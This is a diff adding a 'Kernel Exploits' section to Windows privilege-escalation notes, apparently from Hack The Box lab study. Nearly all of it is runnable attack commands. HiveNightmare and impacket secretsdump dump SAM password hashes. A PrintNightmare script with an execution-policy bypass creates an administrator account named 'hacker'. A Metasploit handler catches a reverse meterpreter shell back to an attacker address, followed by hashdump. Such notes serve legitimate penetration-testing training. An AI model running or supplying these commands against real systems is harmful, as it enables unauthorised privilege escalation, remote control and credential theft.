@@ -120,3 +120,53 @@ net localgroup administrators htb-student /delete
 Start-Process powershell -Verb RunAs
 Get-Content "C:\Users\Administrator\Desktop\WeakPerms\flag.txt"
 ```
+
+# Kernel Exploits
+[Microsoft Security Vulns](https://msrc.microsoft.com/update-guide/vulnerability)
+
+[HiveNightmare-POC](https://github.com/GossiTheDog/HiveNightmare)
+```cmd
+icacls c:\Windows\System32\config\SAM
+
+.\HiveNightmare.exe
+```
+
+```bash
+impacket-secretsdump -sam SAM-2021-08-07 -system SYSTEM-2021-08-07 -security SECURITY-2021-08-07 local
+```
+
+[PrintNightmare-POC](https://www.netspi.com/blog/technical/network-penetration-testing/15-ways-to-bypass-the-powershell-execution-policy/)
+
+```powershell
+Set-ExecutionPolicy Bypass -Scope Process
+Import-Module .\CVE-2021-1675.ps1
+Invoke-Nightmare -NewUser "hacker" -NewPassword "Pwnd1234!" -DriverName "PrintIt"
+
+net user hacker
+```
+
+### Missing Patches
+```powershell
+systeminfo
+wmic qfe list brief
+Get-Hotfix
+```
+
+### Metasploit
+Make a file with these commands
+```shellsession
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_https
+set LHOST <our_ip>
+set LPORT 8443
+exploit
+```
+
+`sudo msfconsole -r handler.rc`
+`netstart MozillaMaintenance`
+
+```shellsession
+getuid
+sysinfo
+hashdump
+```
